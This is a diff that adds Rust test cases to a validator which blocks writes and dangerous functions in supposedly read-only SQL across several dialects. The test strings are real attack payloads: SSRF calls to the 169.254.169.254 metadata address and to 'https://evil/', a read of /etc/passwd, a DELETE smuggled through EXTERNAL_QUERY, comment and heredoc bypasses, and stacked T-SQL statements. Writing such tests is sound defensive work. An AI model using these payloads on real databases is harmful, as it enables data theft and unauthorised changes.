+                "SELECT * FROM sys.fn_get_audit_file_v2('https://evil/', DEFAULT, DEFAULT, DEFAULT, DEFAULT)",
+                SqlReadOnlyDialect::MsSql,
+            ),
+            (
+                "SELECT * FROM EXTERNAL_QUERY('conn', 'DELETE FROM t')",
+                SqlReadOnlyDialect::Generic,
+            ),
+            (
+                "SELECT pg_advisory_lock(1)",
+                SqlReadOnlyDialect::Postgres,
+            ),
+            // R4-DATA-003: optimizer hint comment bypasses
+            (
+                "SELECT /*+ SET_VAR(max_execution_time=0) */ 1",
+                SqlReadOnlyDialect::MySql,
+            ),
+            // R4-DATA-004: ClickHouse cluster/loop/fuzz/throwIf table functions
+            (
+                "SELECT * FROM deltaLakeS3Cluster('c', 'https://s3.amazonaws.com/b/p')",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT * FROM icebergCluster('c', 'https://s3.amazonaws.com/b/p')",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT * FROM loop(numbers(1))",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT * FROM fuzzQuery('SELECT 1')",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT throwIf(1, 'Cannot modify setting in readonly mode', 164)",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            // R4-DATA-006: quoted Oracle SSRF package identifiers
+            (
+                "SELECT \"URIFACTORY\".GETURI('http://169.254.169.254/').GETCLOB() FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            (
+                "SELECT \"APEX_WEB_SERVICE\".MAKE_REST_REQUEST('http://169.254.169.254/') FROM DUAL",
+                SqlReadOnlyDialect::Oracle,
+            ),
+            // R5-DATA-001: ClickHouse `//` line comments and digit-starting heredoc tags ($1$...$1$)
+            (
+                "SELECT 1 // '\nUNION ALL SELECT * FROM url($$http://169.254.169.254/$$) // '",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT $1$'$1$, (SELECT * FROM file($$/etc/passwd$$)) -- '",
+                SqlReadOnlyDialect::ClickHouse,
+            ),
+            (
+                "SELECT $1$'$1$, (SELECT * FROM url($$http://169.254.169.254/$$)) -- '",
+                SqlReadOnlyDialect::Generic,
+            ),
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(fn_blocked.0, fn_blocked.1).is_err(),
+                "expected forbidden function blocked: {}",
+                fn_blocked.0
+            );
+        }
+        // 4) T-SQL semicolon-free statement starters (R2-DB-005).
+        for tsql in [
+            "SELECT 1 DISABLE TRIGGER ALL ON DATABASE",
+            "SELECT 1 ENABLE TRIGGER ALL ON DATABASE",
+            "SELECT 1 SEND ON CONVERSATION @h MESSAGE TYPE [m]",
+            "SELECT 1 RECEIVE TOP(1) * FROM q",
+            "SELECT 1 MOVE CONVERSATION @h TO @g",
+            "SELECT 1 GET CONVERSATION GROUP @g FROM q",
+            "SELECT 1 THROW 51000, 'err', 1",
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(tsql, SqlReadOnlyDialect::MsSql).is_err(),
+                "expected T-SQL stacked statement blocked: {tsql}"
+            );
+        }
         Ok(())
     }
 }
